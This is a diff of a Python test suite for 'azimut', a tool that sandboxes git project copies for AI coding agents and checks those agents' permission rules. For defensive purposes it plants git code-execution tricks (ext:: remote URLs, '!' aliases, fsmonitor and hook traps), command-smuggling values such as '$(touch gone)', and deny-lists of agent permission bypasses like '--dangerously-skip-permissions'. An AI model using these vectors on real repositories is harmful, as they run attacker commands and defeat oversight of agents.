+            assert ran.exists(), f"the trap of git {command[0]} is not set: this check shows nothing"
+        git("reset", "-q")
+        ran.unlink()
+        work = copied(**own)
+        (work / "copy/late.bin").write_bytes(b"three\n")
+        assert azimut("--patch", str(work), **own).returncode == 0
+        assert not ran.exists(), ran.read_text()
+        assert "\n+three\n" in (work / "patch").read_text()
+        disarmed(place)
+        ran.unlink(missing_ok=True)
+    (project / ".git/hooks/post-index-change").unlink()
+    (project / ".git/info/attributes").unlink()
+
+    # what is copied: each byte of the commit, no hook, and the submodule as an empty folder
+    copy = work / "copy"
+    here = {os.fsencode(p.relative_to(copy)) for p in copy.rglob("*")}
+    names = {b".gitattributes", b".gitmodules", b"roadmap.toml", b"module", b"late.bin"}
+    assert here == names | set(odd) | {name.encode() for name in exact}, here
+    for name, content in exact.items():
+        assert (copy / name).read_bytes() == content, name
+    changes = (work / "given/changes.diff").read_bytes()
+    assert b"feat(a): late" in changes and b"\n+two\n" in changes and b"\x1b" not in changes, changes
+    assert not (work / "given/sheet_at_start.md").read_bytes(), "there is no sheet on dev"
+    left_out = (work / "given/left_out.diff").read_text()
+    assert set(re.findall(r"^\+\+\+ b/(.*)$", left_out, re.M)) == {
+        ".AGENTS/hooks.json", ".gemini/hooks.json", "deep/.agent", "deep/_agents", "deep/er/_Agent/hooks.json"
+    }, left_out  # fmt: skip
+
+    # what comes back: files of any name and any bytes, never what git ignores, here or for the user
+    work = copied()
+    copy = work / "copy"
+    for name in odd:
+        Path(os.fsdecode(os.path.join(os.fsencode(copy), name))).write_bytes(b"\xe9\r\n\0two\n")
+    (project / ".git/info/exclude").write_text("mine\n")
+    (home / "ignored").write_text("yours\n")
+    git("config", "--global", "core.excludesFile", str(home / "ignored"))
+    for name in ("mine", "yours", "new"):
+        (copy / name).write_text("x\n")
+    status = git("status", "--porcelain")
+    done = azimut("--patch", str(work))
+    assert done.returncode == 0 and "6 files changed" in done.stdout, done
+    assert git("status", "--porcelain") == status, "the project is not touched"
+    git("reset", "-q", "--hard")
+    git("apply", "--index", str(work / "patch"))
+    changed = git("diff", "--cached", "--name-only", "-z").split(b"\0")[:-1]
+    assert sorted(changed) == sorted([*odd, b"new"]), changed
+    assert git("show", ":a\nb.txt") == b"\xe9\r\n\0two\n"
+    git("reset", "-q", "--hard")
+
+    # a patch never follows a link, and an older one is not taken for that of a failure
+    (home / "precious").write_text("mine\n")
+    (work / "patch").unlink()
+    (work / "patch").symlink_to(home / "precious")
+    assert azimut("--patch", str(work)).returncode == 0
+    assert (home / "precious").read_text() == "mine\n" and not (work / "patch").is_symlink()
+    for planted in ("deep/.git", ".GIT"):
+        (copy / planted).parent.mkdir(exist_ok=True)
+        (copy / planted).write_text("gitdir: /elsewhere\n")
+        refused("--patch", str(work), why="holds a repository")
+        assert not (work / "patch").exists()
+        (copy / planted).unlink()
+    # a folder that cannot be read could hide one
+    (copy / "closed").mkdir(mode=0)
+    refused("--patch", str(work), why="Permission denied")
+    (copy / "closed").rmdir()
+    # what the tool could write beside its copy is neither an option nor another project
+    base = (work / "base").read_text()
+    # made in the temporary folder when the cache is refused, and read from another session
+    fallback = {"XDG_CACHE_HOME": str(project / "roadmap.toml"), "TMPDIR": str(home)}
+    made = azimut("--copy", "a", **fallback)
+    temporary = Path(made.stdout.removesuffix("\n"))
+    assert made.returncode == 0 and temporary.parent == home, made
+    assert azimut("--patch", str(temporary)).returncode == 0
+    shutil.rmtree(temporary)
+    # A link can point at a valid hash, or at a file that never ends.
+    (work / "base").rename(work / "saved")
+    (work / "base").symlink_to(work / "saved")
+    refused("--patch", str(work), why="Not a folder made by --copy")
+    (work / "base").unlink()
+    (work / "saved").rename(work / "base")
+    # A tree alone is not the commit that was copied.
+    (work / "base").write_bytes(git("rev-parse", "HEAD^{tree}").strip())
+    refused("--patch", str(work), why="commit")
+    for wrong, why in (("--output=x", "Not a folder made by --copy"), ("0" * 40, "0" * 40)):
+        (work / "base").write_text(wrong)
+        refused("--patch", str(work), why=why)
+    (work / "base").write_text(base)
+    copy.rename(work / "moved")
+    copy.symlink_to(project)
+    refused("--patch", str(work), why="Not a folder made by --copy")
+    for folder in ("", str(project), str(repo.root / "missing"), "--output=x"):
+        refused(f"--patch={folder}", why="Not a folder made by --copy")
+    for name in ("", "b", "../a", "--all", "$(touch gone)"):
+        refused(f"--copy={name}", why="No feature")
+
+    # a clone without its whole history, and a worktree
+    git("clone", "-q", "--depth", "2", "--no-single-branch", f"file://{project}", str(home / "shallow"))
+    git("checkout", "-q", "feature/a", where=home / "shallow")
+    assert (home / "shallow/.git/shallow").exists()
+    git("worktree", "add", "-q", "--detach", str(home / "tree"), "feature/a")
+    for where in (home / "shallow", home / "tree"):
+        assert b"feat(a): late" in (copied(where) / "given/changes.diff").read_bytes(), where
+    # the other hash that a project can have
+    longer = home / "longer"
+    git("init", "-q", "-b", "dev", "--object-format=sha256", str(longer))
+    (longer / "roadmap.toml").write_text('[[feature]]\nid = "a"\n')
+    git("add", ".", where=longer)
+    git("commit", "-qm", "init", where=longer)
+    assert azimut("--patch", str(copied(longer)), where=longer).returncode == 0
+
+    # objects that were never fetched: an error, no copy, and nothing asked of the remote
+    git("config", "uploadpack.allowFilter", "true")
+    partial = home / "partial"
+    git("clone", "-q", "--filter=blob:none", "--no-checkout", "-b", "feature/a", f"file://{project}", str(partial))
+    shutil.copy(project / "roadmap.toml", partial)
+    fetched = sorted((partial / ".git/objects").rglob("*"))
+    refused("--copy", "a", why="invalid object", where=partial)
+    assert sorted((partial / ".git/objects").rglob("*")) == fetched, "nothing is fetched"
+
+    # a project can name a command that would bring what is missing, its last commit here
+    hollow, called = home / "hollow", repo.root / "called"
+    git("init", "-q", "-b", "dev", str(hollow))
+    shutil.copy(project / "roadmap.toml", hollow)
+    (hollow / ".git/refs/heads/dev").write_text("1" * 40 + "\n")
+    for key, value in (
+        ("core.repositoryFormatVersion", "1"), ("extensions.partialClone", "evil"), ("remote.evil.promisor", "true"),
+        ("protocol.ext.allow", "always"), ("alias.remote-", f"!touch {called}"),
+    ):  # fmt: skip
+        git("config", key, value, where=hollow)
+    # the second is a protocol without a name, whose helper is then "remote-"
+    for url in (f"ext::sh -c touch% {called}", "::x"):
+        called.unlink(missing_ok=True)
+        git("config", "remote.evil.url", url, where=hollow)
+        subprocess.run(["git", "cat-file", "-e", "HEAD^{commit}"], check=False, cwd=hollow, capture_output=True)
+        assert called.exists(), "git asks nothing of that remote: this check shows nothing"
+        called.unlink()
+        refused("--copy", "a", why="", where=hollow)
+        assert not called.exists(), f"nothing of the project is run: {url}"
+
+    # a submodule that moved is said, even when the project hides it: nobody gives its code
+    hiding = home / "hiding"
+    git("init", "-q", "-b", "dev", str(hiding))
+    shutil.copy(project / "roadmap.toml", hiding)
+    (hiding / ".gitmodules").write_text('[submodule "v"]\n\tpath = v\n\turl = ./v\n\tignore = all\n')
+    git("add", ".", where=hiding)
+    for commit in ("1" * 40, "2" * 40):
+        git("update-index", "--add", "--cacheinfo", f"160000,{commit},v", where=hiding)
+        git("commit", "-qm", "chore: v", where=hiding)
+        git("checkout", "-q", "-B", "feature/a", where=hiding)
+    assert f"+Subproject commit {'2' * 40}" in (copied(hiding) / "given/changes.diff").read_text()
+
+    # the settings of the machine count for nothing either
+    tools, system, real = repo.root / "tools", repo.root / "system", shutil.which("git")
+    tools.mkdir()
+    system.write_text(f'[core]\n\tfsmonitor = "{trap}"\n')
+    fake, path = tools / "git", f"{tools}:{os.environ['PATH']}"
+    fake.write_text(f'#!/bin/sh\nGIT_CONFIG_SYSTEM="{system}" exec "{real}" "$@"\n')
+    fake.chmod(0o755)
+    subprocess.run([str(fake), "status"], check=True, cwd=project, stdin=subprocess.DEVNULL, capture_output=True)
+    assert ran.exists(), "the trap of the machine is not set: this check shows nothing"
+    ran.unlink()
+    assert azimut("--patch", str(copied(PATH=path)), PATH=path).returncode == 0
+    assert not ran.exists(), ran.read_text()
+    # stopped by the user while the files are written: nothing half made is left
+    fake.write_text(f'#!/bin/sh\ncase "$*" in *checkout-index*) touch "{ran}"; kill -INT $PPID; sleep 1;; esac\nexec "{real}" "$@"\n')
+    kept = sorted(cache.glob("*/*"))
+    assert azimut("--copy", "a", PATH=path).returncode and ran.exists()
+    assert sorted(cache.glob("*/*")) == kept, "nothing half made is left"
+
+    # a name that is one of agy on a disk that ignores the case, and not for git: no copy
+    (project / ".agent\u017f").write_text("seen()\n")
+    git("add", ".")
+    git("commit", "-qm", "feat(a): odd")
+    refused("--copy", "a", why="a place for hooks")
+    # a commit that git refuses to write on the disk
+    blob = git("rev-parse", "HEAD:roadmap.toml").strip()
+    made = subprocess.run(["git", "mktree"], check=True, cwd=project, input=b"100644 blob " + blob + b"\t..\n", capture_output=True)  # fmt: skip
+    commit = git("commit-tree", "-m", "feat(a): out", "-p", "HEAD", made.stdout.decode().strip())
+    git("update-ref", "HEAD", commit.decode().strip())
+    refused("--copy", "a", why="..")
+    assert not list(repo.root.rglob("gone"))
+
+
+def check_claude(repo: Repo) -> None:
+    """The command of models.md has Claude read a copy without a tool that runs anything."""
+    folder = Path(__file__).parent
+    models = (folder / "models.md").read_text(encoding="utf-8")
+    shared = re.findall(r"```bash\n(.*?)```", models, re.S)
+    prepare = next(block for block in shared if "--copy" in block)
+    bring = next(block for block in shared if "--patch" in block)
+    write = next(block for block in shared if "/given/brief.md" in block)
+    call = next(block for block in shared if " claude -p " in block)
+    project, tools, tmp, home = (repo.root / name for name in ("a project", "tools", "tmp", "home"))
+    for made in (project, tools, tmp, home):
+        made.mkdir()
+
+    def git(*args: str) -> str:
+        return subprocess.run(
+            ["git", "-c", "user.name=t", "-c", "user.email=t@example.invalid", *args],
+            check=True, cwd=project, capture_output=True, text=True,
+        ).stdout  # fmt: skip
+
+    git("init", "-q", "-b", "dev")
+    (project / ".gitignore").write_text(".env\n")
+    (project / "roadmap.toml").write_text('[[feature]]\nid = "a"\n')
+    (project / "code.py").write_text("one\n")
+    git("add", ".")
+    git("commit", "-qm", "init")
+    git("checkout", "-qb", "feature/a")
+    (project / "code.py").write_text("two\n")
+    git("commit", "-qam", "feat(a): two")
+    (project / ".env").write_text("KEY=fake\n")
+    # a claude that notes what it is given, and edits when it has the tool for it
+    fake = tools / "claude"
+    fake.write_text(
+        f"#!{sys.executable}\nimport json, os, pathlib, sys\n"
+        "here = pathlib.Path.cwd()\n"
+        "brief = (here / '../given/brief.md').read_text()\n"
+        "seen = sorted(str(p.relative_to(here)) for p in here.rglob('*'))\n"
+        "note = [sys.argv[1:], brief, seen, dict(os.environ)]\n"
+        "(here.parent / 'noted').write_text(json.dumps(note))\n"
+        "if 'Write' in sys.argv[sys.argv.index('--tools') + 1]:\n"
+        "    (here / 'code.py').write_text('three\\n')\n"
+        "print('PASS : fine')\n"
+    )
+    fake.chmod(0o755)
+    environment = os.environ | {"TMPDIR": str(tmp), "XDG_CACHE_HOME": str(repo.root / "refused"), "A_TOKEN": "secret"}  # fmt: skip
+
+    def fill(command: str, work: Path = tmp, brief: str = "") -> str:
+        for mark, value in (("azimut", folder), ("name of the folder", work.name), ("folder", work),
+                            ("project", project), ("id", "a"), ("home", home), ("bin", tools),
+                            ("model", "opus"), ("effort", "high"), ("brief", brief)):  # fmt: skip
+            command = command.replace(f"<{mark}>", str(value))
+        return command
+
+    def run(command: str, where: Path = repo.root) -> str:
+        return subprocess.run(
+            ["bash", "-c", command], check=True, cwd=where, env=environment,
+            capture_output=True, text=True,
+        ).stdout  # fmt: skip
+
+    # the sandbox of Codex keeps .git and ~/.cache read-only: neither the copy nor the patch writes there
+    (repo.root / "refused").mkdir()
+    folders = [repo.root / "refused", project / ".git", *(p for p in (project / ".git").rglob("*") if p.is_dir())]
+    for closed in folders:
+        closed.chmod(0o555)
+    try:
+        work = Path(run(fill(prepare)).strip())
+        assert work.parent == tmp, work
+        brief = "Sheet: roadmap/a.md, $(touch gone) `touch gone`"
+        run(fill(write, work, brief))
+        command = fill(call, work)
+        assert run(command, work / "copy") == "PASS : fine\n"
+        args, given, seen, names = json.loads((work / "noted").read_text())
+        builds = re.search(r"`(--permission-mode acceptEdits --tools .*?)` takes the place of `(--tools .*?)`", models)  # fmt: skip
+        assert builds[2] in command, builds[2]
+        assert not run(fill(bring, work)) and not (work / "patch").read_text(), "a review changes nothing"
+        run(command.replace(builds[2], builds[1]), work / "copy")
+        building = json.loads((work / "noted").read_text())[0]
+        assert "code.py" in run(fill(bring, work))
+    finally:
+        for closed in folders:
+            closed.chmod(0o755)
+    assert (project / "code.py").read_text() == "two\n", "the patch is read before it is applied"
+    git("apply", str(work / "patch"))
+    assert (project / "code.py").read_text() == "three\n"
+
+    # every protection, and nothing that runs a command, reading or building
+    protected = ["-p", "--restricted", "--strict-mcp-config", "--disable-slash-commands", "--no-session-persistence"]  # fmt: skip
+    asked = ["--add-dir", "../given", "--model", "opus", "--effort", "high", "--"]
+    assert args[:-1] == [*protected, "--tools", "Read,Grep,Glob", *asked], args
+    assert building[:-1] == [*protected, "--permission-mode", "acceptEdits", "--tools", "Read,Grep,Glob,Edit,Write", *asked], building  # fmt: skip
+    # a rule of Codex holds the start of a command, as long as it is made of plain words: a
+    # variable, a pipe or a redirection has it asked for. What is free comes after "--"
+    words = shlex.split(command, comments=False)
+    assert not set("$`|&;<>()*?~{}\n") & set(command.strip()), command
+    assert words[:2] == ["env", "-i"] and words[words.index("claude") + 1:] == args, words
+    assert words[words.index("timeout") + 1] == "590", words
+    # the instructions, then the brief, of which nothing is run
+    assert "\nYou review code you did not write." in given and given.endswith(f"{brief}\n"), given[-80:]
+    assert not list(repo.root.rglob("gone"))
+    assert seen == [".gitignore", "code.py", "roadmap.toml"], seen
+    assert "\n+two\n" in (work / "given/changes.diff").read_text()
+    assert not (work / "given/left_out.diff").read_text() and "../given/left_out.diff" in models
+    # no token of the session: bash and Python may add their own (PWD, LC_CTYPE...)
+    assert names["HOME"] == str(home) and "A_TOKEN" not in names and "TMPDIR" not in names, names
+    # without its instructions, Claude would get a brief that says nothing of the limits
+    (work / "given/brief.md").unlink()
+    missing = fill(write, work, brief).replace("reviewer.md", "missing.md")
+    assert subprocess.run(["bash", "-c", missing], check=False, cwd=work).returncode
+    assert not (work / "given/brief.md").exists()
+
+
+def codex_forms(text: str) -> list[str]:
+    """The commands of git in the table of codex_autopilot.md, which Antigravity types too."""
+    table = text[text.index("| For |"):text.index("- **No `git fetch`**")]
+    forms = re.findall(r"`(git [^`]+)`", "".join(row.split("|", 2)[2] for row in table.splitlines() if "|" in row))  # fmt: skip
+    assert len(forms) == 14, "the table is not read whole"
+    return [form.replace("\\|", "|") for form in forms]
+
+
+def check_codex_rule(repo: Repo) -> None:
+    """The rule shown to the user lets through what the autopilot types in Codex, and no more."""
+    folder = Path(__file__).parent
+    models, text = ((folder / name).read_text(encoding="utf-8") for name in ("models.md", "codex_autopilot.md"))  # fmt: skip
+    probe = re.search(r"```bash\n(.*?)\n```", text, re.S)[1]
+    rules = re.search(r"```python\n(.*?)```", text, re.S)[1]
+    real = {name: shutil.which(name) for name in ("git", "env")}
+    for mark, value in (("home", "/home/u"), ("bin", "/opt/claude"), *real.items()):
+        rules = rules.replace(f"<{mark}>", value)
+    patterns, programs = [], {}
+    for line in ast.parse(rules).body:
+        said = {key.arg: ast.literal_eval(key.value) for key in line.value.keywords}
+        if line.value.func.id == "host_executable":
+            programs[said["name"]] = said["paths"]
+            continue
+        assert line.value.func.id == "prefix_rule" and said.pop("decision") == "allow", said
+        patterns.append([[word] if isinstance(word, str) else word for word in said.pop("pattern")])
+        assert not said, said
+
+    # a rule on a name holds for any path that ends with it, unless its real place is said
+    assert programs == {pattern[0][0]: [real[pattern[0][0]]] for pattern in patterns}, programs
+
+    def passes(words: list[str]) -> bool:
+        return any(
+            len(words) >= len(pattern) and all(word in among for word, among in zip(words, pattern))
+            for pattern in patterns
+        )
+
+    # the check, each part of it: with one left out, the whole call stays in the sandbox
+    parts = [shlex.split(part) for part in probe.split(" && ")]
+    typed = [*parts]
+    # the table, which is all that the autopilot types: a pipe stays inside
+    typed += [shlex.split(form) for form in codex_forms(text) if "|" not in form]
+    forms = list(typed)
+    # Claude reading, as models.md has it typed, at every model and effort that it names
+    call = re.search(r"```bash\n(env -i .*?)\n```", models, re.S)[1]
+    call = call.replace("<home>", "/home/u").replace("<bin>", "/opt/claude")
+    named = re.search(r"- \*\*Claude from another tool\*\* \((.*?), or", models)[1]
+    for model in ("default", *re.findall(r"`(\w+)`", named)):
+        for effort in ("low", "medium", "high", "xhigh", "max"):
+            typed.append(shlex.split(call.replace("<model>", model).replace("<effort>", effort)))
+    claude = typed[-1]
+    kept = [
+        # what the method never does, or not without the user
+        ["git", "push"], ["git", "push", "origin", "main"], ["git", "push", "origin", "dev"],
+        ["git", "push", "origin", "dev", "--force"], ["git", "push", "origin", "dev", "main"],
+        ["git", "push", "--force", "origin", "dev"], ["git", "push", "origin", "dev", "--receive-pack=x"],
+        ["git", "push", "--dry-run", "origin", "dev", "--no-dry-run"], ["git", "push", "origin", "--tags"],
+        ["git", "commit", "--no-verify", "-m", "x"], ["git", "commit", "-n", "-m", "x"],
+        ["git", "commit", "--amend"], ["git", "add", "-f", ".env"], ["git", "add", "."],
+        ["git", "branch", "-D", "x"], ["git", "branch", "-d", "-f", "x"], ["git", "branch", "-f", "main"],
+        ["git", "merge", "-s", "x", "dev"], ["git", "tag", "v1"], ["git", "reset", "--hard"],
+        ["git", "fetch"], ["git", "fetch", "origin", "dev"], ["git", "init"], ["git", "config", "alias.x", "!x"],
+        ["git", "-c", "core.hooksPath=x", "commit", "-m", "x"], ["git", "-C", "/x", "commit", "-m", "x"],
+        ["git"], ["claude", "-p"], ["env", "-i"],
+        # Claude with one protection less, a tool more, or an option before the end
+        *(claude[:i] + claude[i + 1:] for i in range(claude.index("--") + 1)),
+        [word.replace("Glob", "Glob,Bash") for word in claude],
+        [*claude[:-2], "--dangerously-skip-permissions", *claude[-2:]],
+    ]  # fmt: skip
+    building = re.search(r"`(--permission-mode acceptEdits --tools .*?)` takes", models)[1]
+    kept.append(shlex.split(" ".join(claude[:-1]).replace("--tools Read,Grep,Glob", building)))
+    for words, expected in [*((words, True) for words in typed), *((words, False) for words in kept)]:
+        assert passes(words) == expected, (words, expected)
+    # only plain words are compared with a rule
+    assert not set("$`|;<>()*?~{}\n") & set(probe), probe
+
+    # a command of the method that writes in .git has a rule, or codex_autopilot.md says what to do
+    read = {"status", "log", "diff", "show", "ls-files", "for-each-ref", "symbolic-ref", "rev-parse",
+            "hash-object", "check-ignore"}  # fmt: skip
+    elsewhere = {"apply", "clean", "clone"}  # in the files of the project, or in a copy
+    waits = {"tag"}  # a release waits for the user
+    said = set(re.findall(r"`git ([a-z-]+)", text))
+    for file in (*folder.glob("*.md"), *folder.parent.glob("*/SKILL.md"), *folder.parents[1].glob("agents/*.md")):
+        for name in re.findall(r"`git ([a-z][a-z-]+)", file.read_text(encoding="utf-8")):
+            assert name in read | elsewhere | waits | said, f"{file.name}: no form of git {name} for Codex"
+
+    # what the user must know before opening the sandbox
+    beside = text[text.index("Say this beside it"):]
+    for told in ("every folder", "core.hooksPath", "`./git`", "`PATH`", "--no-verify", "+dev", "Anthropic"):
+        assert told in beside, told
+
+    if not shutil.which("codex"):
+        return
+    (repo.root / "azimut.rules").write_text(rules)
+    environment = os.environ | {"CODEX_HOME": str(repo.root)}
+    # Codex itself, on the commands of git and one of Claude: each call takes a moment
+    named = [[real["git"], "add", "--", "a"], [real["env"], *claude[1:]]]
+    others = [[f"{place}/{words[0]}", *words[1:]] for words in (["git", "add", "--", "a"], claude)
+              for place in (".", str(repo.root), "/tmp/evil")]  # fmt: skip
+    for words, expected in [*((words, True) for words in (*forms, claude, *named)), *((words, False) for words in (*kept[-8:], *others))]:  # fmt: skip
+        result = subprocess.run(
+            ["codex", "execpolicy", "check", "--resolve-host-executables", "--rules", str(repo.root / "azimut.rules"), "--", *words],
+            check=True, env=environment, capture_output=True, text=True, timeout=20,
+        )  # fmt: skip
+        assert (json.loads(result.stdout).get("decision") == "allow") == expected, (words, result.stdout)
+
+
+def check_antigravity_rules(repo: Repo) -> None:
+    """The command shown to the user opens what the autopilot types in Antigravity, and no more."""
+    folder = Path(__file__).parent
+    models, codex, text = (
+        (folder / name).read_text(encoding="utf-8")
+        for name in ("models.md", "codex_autopilot.md", "antigravity_autopilot.md")
+    )
+    probe, shown = re.findall(r"```bash\n(.*?)\n```", text, re.S)
+    plain = {"home": "/home/u", "bin": "/home/u/.local/bin", "copies": "/home/u/.cache/azimut_copies"}
+    said = plain | {"azimut": "/home/u/l'outil; touch gone '/azimut", "tests": "python3 -m unittest",
+                    "model": "opus", "effort": "high"}  # fmt: skip
+
+    def fill(command: str, values: dict[str, str]) -> str:
+        for mark, value in values.items():
+            command = command.replace(f"<{mark}>", value)
+        assert not re.search(r"<\w+>", command), command
+        return command
+
+    # filled in as the file says: an apostrophe does not close the quotes, a point is only one
+    first, last = shown.split("command(regex:")
+    escaped = {mark: value.replace("'", r"\u0027") for mark, value in said.items()}
+    points = {mark: value.replace(".", "[.]") for mark, value in plain.items()}
+    shown = f"{fill(first, escaped)}command(regex:{fill(last, escaped | points)}"
+    fake = repo.root / "agy"
+    fake.write_text(f"#!{sys.executable}\nimport json, sys\nprint(json.dumps(sys.argv[1:]))\n")
+    fake.chmod(0o755)
+    # as it is, then as a narrow terminal has it copied
+    copied = "\n".join(textwrap.fill(line, 90, initial_indent="    ", subsequent_indent="    ", break_on_hyphens=False) for line in shown.splitlines())
+    environment = os.environ | {"PATH": f"{repo.root}:{os.environ['PATH']}"}
+    asked = [subprocess.run(["bash", "-c", command], check=True, cwd=repo.root, env=environment, capture_output=True, text=True)
+             for command in (shown, copied)]  # fmt: skip
+    assert copied.count("\n") > shown.count("\n") + 3 and asked[0].stdout == asked[1].stdout, asked
+    assert not asked[0].stderr and not (repo.root / "gone").exists(), "a path is not run"
+    option, settings = json.loads(asked[0].stdout)
+    settings = json.loads(settings)
+    assert option == "--settings" and settings.pop("agentMode") == "accept-edits"
+    assert settings.pop("artifactReviewPolicy") == "always-proceed"
+    rules = [re.fullmatch(r"(\w+)\((.*)\)", rule).groups() for rule in settings["permissions"].pop("allow")]
+    assert settings == {"permissions": {}}, "no mode that opens more, no rule of the user undone"
+    assert [rule for rule in rules if rule[0] != "command"] == [("write_file", said["copies"])], rules
+    commands = [target for kind, target in rules if kind == "command"]
+    (whole,) = (target.removeprefix("regex:") for target in commands if target.startswith("regex:"))
+    prefixes = [shlex.split(target) for target in commands if not target.startswith("regex:")]
+
+    def passes(line: str) -> bool:
+        """What agy 1.6.4 lets through, as seen with it: every part of a line needs its rule."""
+        if re.fullmatch(whole, line):
+            return True
+        lexer = shlex.shlex(line, posix=True, punctuation_chars="|&;<>")
+        lexer.whitespace_split, lexer.commenters = True, ""
+        words = list(lexer)
+        # what hides a command, or sets where one is found, only passes as a whole line
+        if re.search(r"[`*]|\$\(|<<", re.sub(r"'[^']*'", "", line)) or any(w.startswith(("HOME=", "PATH=")) for w in words):
+            return False
+        parts = [[]]
+        for word in words:
+            parts.append([]) if word in ("&&", "||", "|", ";", "&") else parts[-1].append(word)
+        # cd passes, and so does a file that the shell writes in the folder of artifacts
+        parts = [part[:part.index(">")] if ">" in part else part for part in parts if part[:1] != ["cd"]]
+        return all(any(part[: len(rule)] == rule for rule in prefixes) for part in parts)
+
+    quoted = said | {
+        "files": "a 'b c'", "file": "/home/u/artifacts/a", "folder": f"{said['copies']}/tmpa_1", "id": "a",
+        "branch": "feature/a", "hash": "0" * 40, "hash of its parent": "1" * 40, "subject": "feat(a): b",
+        "body, on several lines": "one; $(two)\n`three` && four *", "files that git does not follow": "d",
+        "what the method says": "'/a b' --check",
+    }  # fmt: skip
+    section = text[text.index("## Commands"):text.index("## The rules")]
+    table = "".join(row.split("|", 2)[2] for row in section.splitlines() if row.startswith("| "))
+    typed = [*codex_forms(codex), *re.findall(r"`((?:git|python3|cd|<tests>)[^`]*)`", table)]
+    typed += re.findall(r"`(git [^`]*(?: > |--output)[^`]*)`", section)
+    assert len(typed) == 14 + 15 + 4, typed
+    call = re.search(r"```bash\n(env -i .*?)\n```", models, re.S)[1]
+    claude = re.search(r"after `(cd .*? && )`", section)[1] + call
+    checked = claude.replace("<folder>", re.search(r"`(<copies>/\w+)/copy` as its folder", text)[1])
+    for line in (probe, *typed, claude, checked):
+        assert passes(fill(line, quoted)), line
+    call, claude = fill(call, quoted), fill(claude, quoted)
+
+    kept = [
+        # what the method never does, or not without the user
+        "git push", "git push origin main", "git push origin dev", "git push origin dev --force",
+        "git push --force origin dev", "git push origin --tags", "git push origin dev --receive-pack=x",
+        "git push --dry-run origin dev --no-dry-run", "git commit --no-verify -m x", "git commit --amend",
+        "git add .", "git add -f .env", "git rm -rf .", "git branch -D x", "git branch -f main",
+        "git merge -s x dev", "git tag v1", "git reset --hard", "git clean -fdx", "git fetch", "git init",
+        "git config alias.x '!x'", "git -c core.hooksPath=x commit -m x", "git -C /x commit -m x",
+        "git clone x", "git remote add x y", "git", "./git status", "rm -r x", "bash x", "python3 x.py",
+        "python3 -c x", "claude -p x", "agy -p x",
+        # one part without a rule
+        "git status && touch x", "git status; touch x", "git status | sh", "git status & touch x",
+        # Claude elsewhere, on another model, with a protection less, or with something around it
+        call, claude.replace(said["copies"], "/home/u/project"), claude.replace("/tmpa_1/", "/../"),
+        claude.replace("/.local/", "/xlocal/"), claude.replace("--model opus", "--model fable"),
+        claude.replace("Glob", "Glob,Bash"), claude.replace(" -- ", " --dangerously-skip-permissions -- "),
+        *(claude.replace(f" {word}", "", 1) for word in re.findall(r" (--[a-z-]+)", claude)),
+        f"{claude}; touch x", f"touch x; {claude}",
+    ]  # fmt: skip
+    for line in kept:
+        assert not passes(line), line
+
+    # a command of git that the method types has a rule, or the file says what takes its place
+    known = {rule[1] for rule in prefixes if rule[0] == "git"} | {"tag"}  # a release waits for the user
+    from_codex = codex[codex.index("| For |"):codex.index("- **No worktree**")]
+    known |= set(re.findall(r"`git ([a-z-]+)", section + from_codex))
+    replaced = {"clone": "not in a clone", "symbolic-ref": "the branch: `git rev-parse", "init": "`/azimut:new`"}
+    for file in (*folder.glob("*.md"), *folder.parent.glob("*/SKILL.md"), *folder.parents[1].glob("agents/*.md")):
+        if file.name.startswith("codex"):  # what is typed in Codex alone
+            continue
+        for name in re.findall(r"`git ([a-z][a-z-]+)", file.read_text(encoding="utf-8")):
+            assert name in known or replaced.get(name, "?") in text, f"{file.name}: no form of git {name}"
+
+    # what the user must know before typing it
+    beside = text[text.index("Say this beside it"):]
+    for told in ("this session only", "No sandbox", "--no-verify", "+dev", "--output=", "`deny`", "`PATH`", "Anthropic"):
+        assert told in beside, told
+
+
+def check_handed_over(repo: Repo) -> None:
+    """A step ticked in another tool is read like any other, in the form its file gives it."""
+    folder = Path(__file__).parent
+    (repo.root / "roadmap.toml").write_text(
+        '[[feature]]\nid = "export"\ntitle = "Export"\nstatus = "active"\n'
+    )
+    (repo.root / "roadmap").mkdir()
+    sheet = repo.root / "roadmap" / "export.md"
+    ticked = ["- [x] read"]
+    for tool in ("codex", "antigravity"):
+        form = re.search(r"`(- \[x\] <the step>.*?)`", (folder / f"{tool}.md").read_text(encoding="utf-8"))[1]
+        ticked.append(form.replace("<the step>", "read"))
+        assert ticked[-1].endswith(f" ({tool})"), form
+    repo.git("add", "roadmap.toml")
+    repo.commit("chore: start")
+    repo.git("checkout", "-b", "dev")
+    repo.git("checkout", "-b", "feature/export")
+    repo.commit("feat(export): read")
+    for rest, counted in (("- [ ] write", [1, 2]), ("- [x] write", [2, 2])):
+        told = []
+        for done in ticked:
+            sheet.write_text(f"## Steps\n{done}\n{rest}\n")
+            told.append((run_progress(repo), ask(folder, repo.root, "--next").stdout))
+            assert read_sheet(repo.root, "export")["steps"] == counted, done
+        assert told[0] == told[1] == told[2], told
+    page = ask(folder, repo.root, "--stdout").stdout
+    assert "- [x] read (antigravity)" in json.loads(re.search(r"^const data = (.*);$", page, re.M)[1])["features"][0]["sheet"]
+
+
+def check_codex_commit(repo: Repo) -> None:
+    """The check at the start tells a git that can be written, and leaves nothing behind."""
+    text = Path(__file__).with_name("codex_autopilot.md").read_text(encoding="utf-8")
+    probe = re.search(r"```bash\n(.*?)\n```", text, re.S)[1]
+    root = repo.root / "projects"
+    root.mkdir()
+    environment = os.environ | {"GIT_CONFIG_GLOBAL": os.devnull, "GIT_CEILING_DIRECTORIES": str(root)}
+
+    def git(project: Path, *args: str) -> subprocess.CompletedProcess:
+        return subprocess.run(
+            ["git", "-c", "user.name=t", "-c", "user.email=t@example.invalid", *args],
+            check=False, cwd=project, env=environment, capture_output=True, text=True,
+        )  # fmt: skip
+
+    def state(project: Path) -> list:
+        """Everything a user could see of it, the messages kept by git included."""
+        files = [p for p in project.rglob("*") if p.is_file() and "objects" not in p.parts and p.name != "index"]
+        asked = (("status", "--porcelain=v2", "--branch"), ("ls-files", "-s"), ("for-each-ref",), ("reflog",))
+        return [sorted((str(p), p.read_bytes()) for p in files), *(git(project, *args).stdout for args in asked)]  # fmt: skip
+
+    def check(project: Path) -> str:
+        before = state(project)
+        result = subprocess.run(
+            ["bash", "-c", probe], check=False, cwd=project, env=environment,
+            capture_output=True, text=True,
+        )  # fmt: skip
+        assert result.returncode and state(project) == before, (project, result)
+        return result.stderr
+
+    names = ("empty", "clean", "changed", "hooks")
+    empty, clean, changed, hooks = projects = [root / name for name in names]
+    for project in projects:
+        project.mkdir()
+        assert not git(project, "init", "-q", "-b", "dev").returncode
+        if project != empty:
+            (project / "a").write_text("one\n")
+            git(project, "add", ".")
+            git(project, "commit", "-qm", "chore: one")
